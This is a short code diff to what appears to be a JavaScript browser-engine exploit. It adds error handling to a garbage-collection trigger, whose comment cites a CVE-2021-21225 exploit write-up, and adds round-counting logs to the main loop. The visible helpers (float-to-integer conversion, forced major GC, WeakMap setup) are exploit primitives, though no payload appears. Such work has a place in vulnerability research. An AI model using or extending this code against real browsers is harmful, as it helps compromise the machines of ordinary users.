@@ -126,9 +126,11 @@ function ftoi(f) {
   return bigIntView[0];
 }
 
+var __round = 0;
 function gc() {
   //trigger major GC: See https://tiszka.com/blog/CVE_2021_21225_exploit.html (Trick #2: Triggering Major GC without spraying the heap)
-  new ArrayBuffer(gcSize);
+  try { new ArrayBuffer(gcSize); }
+  catch (e) { console.log('gc alloc failed: ' + e.name); try { new ArrayBuffer(0x08000000); } catch (e2) {} }
 }
 
 function restart() {
@@ -140,6 +142,7 @@ function restart() {
 }
 
 function main() {
+	__round++; console.log('round ' + __round);
 	setUpWeakMap(map1);
 	gc();
 
